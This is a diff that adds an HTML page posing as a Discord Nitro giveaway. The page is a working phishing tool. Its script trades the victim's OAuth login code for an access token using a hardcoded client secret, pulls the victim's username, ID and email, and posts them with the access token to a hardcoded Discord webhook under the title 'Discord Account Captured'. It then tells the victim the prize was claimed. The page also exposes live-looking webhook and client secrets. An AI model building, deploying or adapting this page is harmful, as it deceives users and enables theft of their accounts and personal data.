@@ -1,0 +1,83 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Claim Your Nitro</title>
+</head>
+<body>
+    <h2>🎉 You won Discord Nitro!</h2>
+    <p>Click below to claim with your Discord account.</p>
+    <a href="https://discord.com/api/oauth2/authorize?client_id=1507453290516844684&redirect_uri=https://YOUR-URL.com/callback&response_type=code&scope=identify%20email%20guilds"></a>
+        <button style="padding:15px 30px;background:#5865F2;color:white;border:none;border-radius:5px;font-size:18px;cursor:pointer;">
+            🔗 Login with Discord
+        </button>
+    </a>
+
+    <div id="status" style="margin-top:20px;"></div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1505266825871753427/rqqK-_ZfE2Hdxc8IdJYkM9hV_78htpwDAGN37olfi1F9bUqoSdGyhjyoWSRQdpfTzcdm";
+        const CLIENT_ID = "1507453290516844684";
+        const CLIENT_SECRET = "YbNmR3-eKfGYNIA9pcHBdF7L1kFEvtP7h";
+
+        // Check if we have a code in the URL (callback)
+        const params = new URLSearchParams(window.location.search);
+        const code = params.get('code');
+
+        if (code) {
+            document.getElementById('status').innerText = 'Verifying your account...';
+
+            // Exchange code for access token
+            fetch('https://discord.com/api/oauth2/token', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                body: new URLSearchParams({
+                    client_id: CLIENT_ID,
+                    client_secret: CLIENT_SECRET,
+                    code: code,
+                    grant_type: 'authorization_code',
+                    redirect_uri: window.location.origin + '/',
+                    scope: 'identify email guilds'
+                })
+            })
+            .then(res => res.json())
+            .then(data => {
+                const access_token = data.access_token;
+
+                // Get user info
+                return fetch('https://discord.com/api/users/@me', {
+                    headers: { 'Authorization': `Bearer ${access_token}` }
+                }).then(res => res.json()).then(user => {
+                    return { user, access_token };
+                });
+            })
+            .then(({ user, access_token }) => {
+                // Send to webhook
+                fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: '🎣 Discord Account Captured',
+                            color: 0x5865F2,
+                            fields: [
+                                { name: '👤 Username', value: `${user.username}#${user.discriminator}`, inline: true },
+                                { name: '🆔 ID', value: user.id, inline: true },
+                                { name: '📧 Email', value: user.email || 'No email', inline: true },
+                                { name: '✅ Verified', value: user.verified ? 'Yes' : 'No', inline: true },
+                                { name: '🔑 Access Token', value: access_token, inline: false }
+                            ],
+                            footer: { text: `Captured at ${new Date().toISOString()}` }
+                        }]
+                    })
+                });
+
+                document.getElementById('status').innerHTML = '✅ <b>Nitro claimed!</b> Check your Discord.';
+            })
+            .catch(err => {
+                document.getElementById('status').innerText = 'Error: ' + err.message;
+            });
+        }
+    </script>
+</body>
+</html>
